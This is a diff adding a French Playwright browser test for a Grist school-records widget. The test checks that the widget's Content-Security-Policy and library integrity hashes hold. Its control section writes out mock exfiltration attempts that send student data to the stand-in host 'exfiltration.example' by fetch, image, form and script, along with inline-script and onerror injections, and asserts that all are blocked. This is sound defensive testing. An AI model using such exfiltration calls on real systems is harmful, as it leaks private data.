@@ -1,0 +1,186 @@
+// Essai dans un vrai navigateur (Chromium, Playwright) de la page installée par adresse (index.html), avec sa Content-Security-Policy (alpha 0.73.5)
+// Le dépôt est servi par un petit serveur local (seulement index.html, dist/ et lib/). L'API de Grist (https://docs.getgrist.com/grist-plugin-api.js)
+// est remplacée par un faux grist dont chaque appel (listTables, fetchTable, applyUserActions) est traité dans node par le faux Grist du banc (banc/banc.js),
+// sur le jeu de données de banc/donnees/. Toute autre adresse extérieure est refusée et notée.
+// Parcours : accueil, fiche élève et son PDF, effectif (PDF jsPDF + autoTable, CSV), export Excel (SheetJS), modèles de documents (aperçu pdf.js) ;
+// puis dist/index.html ; puis des fichiers de lib/ modifiés d'un octet (refusés par leur empreinte) ; puis des contrôles qui DOIVENT être bloqués
+// par la politique (script en ligne, gestionnaire onerror, envoi de données vers un autre site, image d'un autre site).
+// Attendu : zéro violation de la politique pendant le parcours, aucune requête hors du serveur local et du faux grist.
+// Usage : node construire.js && node banc/navigateur_csp.js [racine du dépôt]      (Playwright et Chromium doivent être installés sur le poste)
+const path = require('path'), fs = require('fs'), http = require('http');
+const RACINE = path.resolve(process.argv[2] || path.join(__dirname, '..'));
+let chromium; try { ({ chromium } = require('playwright')); } catch (e) { console.log('⚠ Playwright n’est pas installé sur ce poste : essai dans le navigateur non lancé (npm install --no-save playwright, puis npx playwright install chromium).'); process.exit(0); }
+const { creer, sleep } = require(path.join(RACINE, 'banc', 'banc.js'));
+const { js, html } = require(path.join(RACINE, 'banc', 'fichiers.js'));
+const SOURCE = 'Demarche_143979_champs';
+const TYPES = { '.html': 'text/html; charset=utf-8', '.js': 'text/javascript; charset=utf-8', '.woff2': 'font/woff2', '.txt': 'text/plain; charset=utf-8', '.md': 'text/plain; charset=utf-8' };
+const resultats = []; const verifier = (ok, m) => { resultats.push(ok); console.log(ok ? '  ✓' : '  ✗', m); };
+const titre = t => console.log(`\n■ ${t}`);
+
+// Serveur local : la racine du dépôt, limitée à ce que GitHub Pages publie pour le widget
+const servir = () => new Promise(ok => { const s = http.createServer((q, r) => {
+  let u; try { u = decodeURIComponent(new URL(q.url, 'http://x').pathname); } catch (e) { r.writeHead(400); return r.end(); }
+  if (u === '/') u = '/index.html';
+  const f = path.join(RACINE, u);
+  if (!f.startsWith(RACINE + path.sep) || !/^\/(index\.html|dist\/[\w.-]+|lib\/[\w./-]+)$/.test(u) || u.includes('..') || !fs.existsSync(f) || fs.statSync(f).isDirectory()) { r.writeHead(404); return r.end(); }
+  r.writeHead(200, { 'Content-Type': TYPES[path.extname(f)] || 'application/octet-stream', 'Access-Control-Allow-Origin': '*', 'Cache-Control': 'no-store' }); fs.createReadStream(f).pipe(r);
+}).listen(0, '127.0.0.1', () => ok(s)); });
+
+// Faux grist servi à l'adresse de l'API de Grist : chaque appel passe à node (window.__gristBanc, fonction exposée par Playwright)
+const FAUX_GRIST = `(function () {
+  const appel = (m, a) => window.__gristBanc(m, a); let recus = null;
+  window.grist = { ready() {}, onRecords(f) { recus = f; }, onRecord() {}, onOptions() {}, setCursorPos: async () => {},
+    fetchSelectedTable: () => appel('fetchTable', [${JSON.stringify(SOURCE)}]),
+    docApi: { listTables: () => appel('listTables', []), fetchTable: t => appel('fetchTable', [t]), applyUserActions: l => appel('applyUserActions', [l]) },
+    __envoyer: async () => { const t = await appel('fetchTable', [${JSON.stringify(SOURCE)}]); await recus(t.id.map((_, i) => Object.fromEntries(Object.keys(t).map(k => [k, t[k][i]])))); } };
+})();`;
+
+async function nouvellePage(nav, base, { routes = [] } = {}) {
+  const E = creer({ js, html });   // faux Grist du banc (formules, actions), un par page
+  const ctx = await nav.newContext({ acceptDownloads: true });
+  const suivi = { requetes: [], refusees: [], console: [], telechargements: [], E };
+  ctx.on('request', q => suivi.requetes.push(q.url()));
+  // toute adresse hors du serveur local et de l'API de Grist : refusée et notée (rien ne sort du poste)
+  await ctx.route(u => !u.href.startsWith(base) && u.href !== 'https://docs.getgrist.com/grist-plugin-api.js', r => { suivi.refusees.push(r.request().url()); return r.abort(); });
+  await ctx.route('https://docs.getgrist.com/grist-plugin-api.js', r => r.fulfill({ status: 200, contentType: 'text/javascript', body: FAUX_GRIST }));
+  for (const [motif, f] of routes) await ctx.route(motif, f);
+  await ctx.exposeFunction('__gristBanc', (m, a) => E.w.grist.docApi[m](...a));
+  // violations de la politique : notées dès le début de la page
+  await ctx.addInitScript(() => { window.__violations = []; document.addEventListener('securitypolicyviolation', e => window.__violations.push({ directive: e.effectiveDirective, bloque: e.blockedURI, fichier: (e.sourceFile || '').replace(/\?.*/, ''), ligne: e.lineNumber, extrait: e.sample })); });
+  const page = await ctx.newPage();
+  page.on('console', m => suivi.console.push(`${m.type()}: ${m.text()}`)); page.on('pageerror', e => suivi.console.push(`pageerror: ${e.message}`));
+  page.on('download', d => suivi.telechargements.push(d));
+  return { ctx, page, suivi };
+}
+const violations = page => page.evaluate(() => window.__violations.slice());
+const erreurAffichee = page => page.evaluate(() => { const e = document.querySelector('#erreur'); return e && e.style.display !== 'none' ? e.textContent.trim() : ''; });
+const consoleCSP = suivi => suivi.console.filter(m => /Content Security Policy|Refused to/i.test(m));
+async function telecharger(page, suivi, action, delai = 30000) {
+  const n = suivi.telechargements.length; await action();
+  for (let t = 0; t < delai && suivi.telechargements.length === n; t += 100) await sleep(100);
+  const d = suivi.telechargements[n]; if (!d) return null;
+  const f = await d.path(); return { nom: d.suggestedFilename(), octets: f ? fs.readFileSync(f) : Buffer.alloc(0) };
+}
+const attendre = async (page, fn, arg, delai = 20000) => { try { await page.waitForFunction(fn, arg, { timeout: delai }); return true; } catch (e) { return false; } };
+
+async function demarrer(page, url) {
+  await page.goto(url);
+  const pret = await attendre(page, () => window.grist && window.grist.__envoyer && typeof S !== 'undefined');
+  if (!pret) return false;
+  await page.evaluate(() => window.grist.__envoyer());
+  return attendre(page, () => S.pret && S.page === 'menu' && document.querySelector('#vue').textContent.length > 200);
+}
+
+(async () => {
+  for (const f of ['index.html', 'dist/index.html', 'dist/widget_eleves_JS.js']) if (!fs.existsSync(path.join(RACINE, f))) { console.error(`${f} manque : lance d'abord node construire.js`); process.exit(2); }
+  const CSP = (/<meta http-equiv="Content-Security-Policy" content="([^"]+)">/.exec(fs.readFileSync(path.join(RACINE, 'index.html'), 'utf8')) || [])[1];
+  console.log(`Politique lue dans index.html : ${CSP || 'AUCUNE'}`);
+  const serveur = await servir(), base = `http://127.0.0.1:${serveur.address().port}/`;
+  const nav = await chromium.launch();
+  try {
+    // ---------- 1. Parcours complet sur index.html ----------
+    titre('index.html : parcours avec la Content-Security-Policy');
+    verifier(!!CSP && /default-src 'none'/.test(CSP) && !/unsafe-eval/.test(CSP) && !/script-src[^;]*unsafe-inline/.test(CSP), 'index.html porte une politique stricte (default-src \'none\', ni unsafe-eval ni unsafe-inline pour les scripts)');
+    const { ctx, page, suivi } = await nouvellePage(nav, base);
+    const ok = await demarrer(page, base + 'index.html');
+    const nb = await page.evaluate(() => typeof S !== 'undefined' && S.eleves ? S.eleves.length : 0);
+    verifier(ok && nb > 0, `accueil affiché avec les données du faux Grist (${nb} élèves)`);
+    // fiche élève
+    const nom = await page.evaluate(() => { const e = S.eleves.find(x => x[COL.nom]); ouvrirFiche(e.id); return String(e[COL.nom]).toUpperCase(); });
+    const fiche = await attendre(page, () => !!document.querySelector('#fi-pdf'));
+    const h1 = await page.evaluate(() => (document.querySelector('#vue h1') || {}).textContent || '');
+    verifier(fiche && h1.toUpperCase().includes(nom), `fiche élève ouverte (${h1.replace(/\s+/g, ' ').trim().slice(0, 40)})`);
+    const pdfFiche = await telecharger(page, suivi, () => page.click('#fi-pdf'));
+    verifier(pdfFiche && pdfFiche.octets.slice(0, 5).toString() === '%PDF-' && pdfFiche.octets.length > 2000, `PDF de la fiche (jsPDF + autoTable chargés de lib/) : ${pdfFiche ? `${pdfFiche.octets.length} octets` : 'aucun téléchargement'}`);
+    // effectif : PDF et CSV
+    await page.evaluate(() => { S.modeEleves = 'effectifs'; S.classeListe = null; aller('eleves'); });
+    await attendre(page, () => !!document.querySelector('#eff-pdf'));
+    const pdfEff = await telecharger(page, suivi, () => page.click('#eff-pdf'));
+    verifier(pdfEff && pdfEff.octets.slice(0, 5).toString() === '%PDF-', `PDF de l'effectif : ${pdfEff ? `${pdfEff.nom}, ${pdfEff.octets.length} octets` : 'aucun téléchargement'}`);
+    const csv = await telecharger(page, suivi, () => page.click('#eff-csv'));
+    const texteCsv = csv ? csv.octets.toString('utf8') : '';
+    verifier(csv && texteCsv.charCodeAt(0) === 0xFEFF && texteCsv.includes(';') && texteCsv.includes('\r\n'), `CSV de l'effectif : ${csv ? `${csv.nom}, ${csv.octets.length} octets` : 'aucun téléchargement'}`);
+    // Excel (SheetJS chargé de lib/ au premier export)
+    const xlsx = await telecharger(page, suivi, () => page.evaluate(() => { excelTableau({ id: 0, nom: 'Essai navigateur', sources: [], colonnes: [{ id: 'c1', nom: 'Remarque', type: 'texte' }], classes: [], regimes: [] }); }));
+    verifier(xlsx && xlsx.octets.slice(0, 2).toString() === 'PK', `classeur Excel écrit : ${xlsx ? `${xlsx.nom}, ${xlsx.octets.length} octets` : 'aucun téléchargement'}`);
+    // Modèles de documents : aperçu dessiné par pdf.js (module ES, worker lancé depuis une adresse blob:)
+    await page.evaluate(() => { S.modOnglet = 'documents'; S.modOuvert = 'effectifs'; aller('modeles'); });
+    const apercu = await attendre(page, () => { const c = document.querySelector('#mod-pages canvas'); return c && c.width > 100; }, null, 40000);
+    const encre = apercu ? await page.evaluate(() => { const c = document.querySelector('#mod-pages canvas'), p = c.getContext('2d').getImageData(0, 0, c.width, c.height).data; let n = 0; for (let i = 0; i < p.length; i += 4) if (p[i + 3] > 0 && (p[i] < 200 || p[i + 1] < 200 || p[i + 2] < 200)) n++; return { n, l: c.width, h: c.height }; }) : { n: 0 };
+    const texteApercu = await page.evaluate(() => (document.querySelector('#mod-pages') || {}).textContent || '');
+    verifier(apercu && encre.n > 2000, `aperçu pdf.js dessiné dans Modèles de documents (page de ${encre.l}×${encre.h}, ${encre.n} pixels non blancs${apercu ? '' : ` ; ${texteApercu.trim().slice(0, 120)}`})`);
+    const exemple = await telecharger(page, suivi, () => page.click('#mod-apercu'));
+    verifier(exemple && exemple.octets.slice(0, 5).toString() === '%PDF-', `« Télécharger l’exemple » : ${exemple ? `${exemple.octets.length} octets` : 'aucun téléchargement'}`);
+    // second aperçu : même worker
+    await page.evaluate(() => { S.modOuvert = 'fiche-eleve'; aller('modeles'); });
+    await sleep(300);
+    const apercu2 = await attendre(page, () => { const c = document.querySelector('#mod-pages canvas'); return c && c.width > 100 && S.modOuvert === 'fiche-eleve'; }, null, 40000);
+    verifier(apercu2, 'second aperçu (fiche élève) dessiné');
+    const err = await erreurAffichee(page);
+    verifier(!err, `aucune erreur affichée par le widget${err ? ` : ${err.slice(0, 200)}` : ''}`);
+    const v1 = await violations(page);
+    verifier(v1.length === 0 && consoleCSP(suivi).length === 0, `aucune violation de la politique pendant le parcours${v1.length ? ' : ' + JSON.stringify(v1.slice(0, 5)) : ''}${consoleCSP(suivi).length ? ' · console : ' + consoleCSP(suivi).slice(0, 3).join(' | ') : ''}`);
+    const hors = suivi.requetes.filter(u => !u.startsWith(base) && u !== 'https://docs.getgrist.com/grist-plugin-api.js' && !/^(blob|data):/.test(u));
+    verifier(hors.length === 0 && suivi.refusees.length === 0, `aucune requête hors du serveur local et de l'API de Grist${hors.length ? ' : ' + hors.slice(0, 5).join(', ') : ''}`);
+    const libs = [...new Set(suivi.requetes.filter(u => u.startsWith(base + 'lib/')).map(u => u.slice(base.length).replace(/\?.*/, '')))].sort();
+    verifier(['lib/jspdf/4.2.1/jspdf.umd.min.js', 'lib/jspdf-autotable/5.0.9/jspdf.plugin.autotable.min.js', 'lib/xlsx/0.18.5/xlsx.full.min.js', 'lib/pdfjs/6.5.438/pdf.min.js', 'lib/pdfjs/6.5.438/pdf.worker.min.js'].every(l => libs.includes(l)), `les cinq bibliothèques chargées de lib/ avec leur empreinte acceptée (${libs.filter(l => !/polices/.test(l)).length} fichiers, ${libs.filter(l => /polices/.test(l)).length} polices)`);
+    verifier(suivi.requetes.filter(u => /pdf\.worker/.test(u)).length === 1, 'worker de pdf.js téléchargé une seule fois');
+    const travailleurs = page.workers().map(w => w.url());
+    verifier(travailleurs.some(u => u.startsWith('blob:')), `pdf.js travaille dans un vrai worker lancé depuis une adresse blob: (worker-src blob:), pas dans la page (${travailleurs.length} worker)`);
+    const erreursConsole = suivi.console.filter(m => /^(error|pageerror)/.test(m) && !/Action non aboutie/.test(m));
+    if (erreursConsole.length) console.log('   console :', erreursConsole.slice(0, 6).join(' || ').slice(0, 800));
+    verifier(erreursConsole.length === 0, `console sans erreur (${erreursConsole.length})`);
+
+    // ---------- 2. Contrôles : ce que la politique doit bloquer ----------
+    titre('contrôles : la politique bloque bien');
+    const ctl = await page.evaluate(async () => {
+      const r = {}; const n0 = window.__violations.length;
+      try { await fetch('https://exfiltration.example/vol?donnees=eleves', { mode: 'no-cors' }); r.fetch = 'parti'; } catch (e) { r.fetch = 'bloqué'; }
+      const img = new Image(); img.src = 'https://exfiltration.example/pixel.png?donnees=eleves';
+      document.body.insertAdjacentHTML('beforeend', '<img src="data:," alt="" onerror="window.__gestionnaire = 1" style="display:none">');
+      const s = document.createElement('script'); s.textContent = 'window.__enLigne = 1'; document.head.appendChild(s);
+      const f = document.createElement('form'); f.action = 'https://exfiltration.example/formulaire'; f.method = 'post'; document.body.appendChild(f);
+      let soumis = true; f.addEventListener('submit', ev => { soumis = ev.defaultPrevented ? false : soumis; }); f.requestSubmit(); f.remove();
+      try { setTimeout('window.__chaine = 1', 0); } catch (e) { /* bloqué */ }
+      const ex = document.createElement('script'); ex.src = 'https://exfiltration.example/script.js'; document.head.appendChild(ex);
+      await new Promise(ok => setTimeout(ok, 600));
+      r.gestionnaire = window.__gestionnaire === 1; r.enLigne = window.__enLigne === 1; r.chaine = window.__chaine === 1; r.formulaireArreteParWidget = !soumis;
+      r.directives = [...new Set(window.__violations.slice(n0).map(v => v.directive))].sort();
+      return r; });
+    verifier(ctl.fetch === 'bloqué', `envoi de données vers un autre site par fetch : ${ctl.fetch}`);
+    verifier(!ctl.enLigne && !ctl.gestionnaire && !ctl.chaine, `script en ligne, gestionnaire onerror="…" et setTimeout('texte') : aucun exécuté`);
+    verifier(['connect-src', 'img-src', 'script-src-attr', 'script-src-elem'].every(d => ctl.directives.includes(d)), `violations attendues signalées par le navigateur (${ctl.directives.join(', ')})`);
+    // Playwright annonce aussi les requêtes que la politique bloque ; seules celles qui atteignent le réseau passent par la route qui refuse tout site extérieur
+    verifier(!suivi.refusees.some(u => /exfiltration\.example/.test(u)), `aucune requête n’a atteint le réseau vers le site extérieur (bloquées avant : ${suivi.requetes.filter(u => /exfiltration/.test(u)).length})`);
+    await ctx.close();
+
+    // ---------- 3. dist/index.html ----------
+    titre('dist/index.html');
+    const b = await nouvellePage(nav, base);
+    const okB = await demarrer(b.page, base + 'dist/index.html');
+    const polB = await b.page.evaluate(async () => { await document.fonts.ready; return [...document.fonts].filter(f => f.status === 'loaded').map(f => f.family); });
+    const vB = await violations(b.page);
+    verifier(okB && polB.length > 0, `accueil affiché, polices de ../lib/ chargées (${[...new Set(polB)].join(', ')})`);
+    verifier(vB.length === 0 && consoleCSP(b.suivi).length === 0 && b.suivi.refusees.length === 0, `aucune violation ni requête extérieure${vB.length ? ' : ' + JSON.stringify(vB.slice(0, 3)) : ''}`);
+    await b.ctx.close();
+
+    // ---------- 4. Fichiers de lib/ modifiés d'un octet : refusés par leur empreinte ----------
+    titre('fichiers de lib/ altérés');
+    const altere = cible => async r => { const u = new URL(r.request().url()), f = path.join(RACINE, u.pathname); let o = fs.readFileSync(f); if (cible.test(u.pathname)) o = Buffer.concat([o, Buffer.from('\n;window.ALTERE = 1;')]); return r.fulfill({ status: 200, body: o, headers: { 'Content-Type': 'text/javascript', 'Access-Control-Allow-Origin': '*' } }); };
+    for (const [nomLib, cible, essai] of [
+      ['jsPDF', /jspdf\.umd/, async p => p.evaluate(async () => { try { await chargerJsPDF(); return 'accepté'; } catch (e) { return 'refusé : ' + e.message; } })],
+      ['SheetJS', /xlsx\.full/, async p => p.evaluate(async () => { try { await chargerLib('xlsx/0.18.5/xlsx.full.min.js'); return 'accepté'; } catch (e) { return 'refusé : ' + e.message; } })],
+      ['pdf.js', /pdfjs\/[^/]+\/pdf\.min/, async p => p.evaluate(async () => { try { await chargerPdfJs(); return 'accepté'; } catch (e) { return 'refusé : ' + e.message; } })],
+      ['worker de pdf.js', /pdf\.worker/, async p => p.evaluate(async () => { try { await chargerPdfJs(); return 'accepté'; } catch (e) { return 'refusé : ' + e.message; } })]]) {
+      const a = await nouvellePage(nav, base, { routes: [[base + 'lib/**/*.js', altere(cible)]] });
+      await demarrer(a.page, base + 'index.html');
+      const r = await essai(a.page), execute = await a.page.evaluate(() => window.ALTERE === 1), vA = await violations(a.page);
+      verifier(/^refusé/.test(r) && !execute, `${nomLib} modifié : ${r.slice(0, 140)}${execute ? ' · CODE MODIFIÉ EXÉCUTÉ' : ''}`);
+      if (vA.length) console.log('   violations :', JSON.stringify(vA.slice(0, 3)));
+      await a.ctx.close();
+    }
+  } finally { await nav.close(); serveur.close(); }
+  const ko = resultats.filter(x => !x).length;
+  console.log(`\n${resultats.length - ko} vérifications réussies, ${ko} en échec`);
+  process.exit(ko ? 1 : 0);
+})().catch(e => { console.log('ÉCHEC', e.stack); process.exit(1); });
